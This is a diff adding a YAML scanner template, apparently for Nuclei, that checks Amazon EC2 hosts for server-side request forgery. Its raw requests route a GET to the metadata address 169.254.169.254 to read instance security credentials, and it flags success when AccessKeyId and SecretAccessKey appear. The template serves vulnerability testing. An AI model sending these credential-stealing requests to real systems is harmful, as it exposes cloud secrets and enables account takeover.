@@ -1,0 +1,37 @@
+id: amazon-ec2-ssrf
+info:
+  name: Amazon EC2 - Server-side request forgery (SSRF)
+  severity: critical
+  tags:
+  - aws
+  - ec2
+  - ssrf
+  - amazon
+  - vuln
+requests:
+- raw:
+  - 'GET {{BaseURL}}/latest/meta-data/identity-credentials/ec2/security-credentials/ec2-instance HTTP/1.1
+
+    Host: {{Hostname}}
+
+
+    '
+  - '@tls-sni: {{Hostname}}
+
+    GET http://169.254.169.254/latest/meta-data/identity-credentials/ec2/security-credentials/ec2-instance HTTP/1.1
+
+    Host: {{Hostname}}
+
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - AccessKeyId
+    - SecretAccessKey
+  - type: status
+    status:
+    - 200
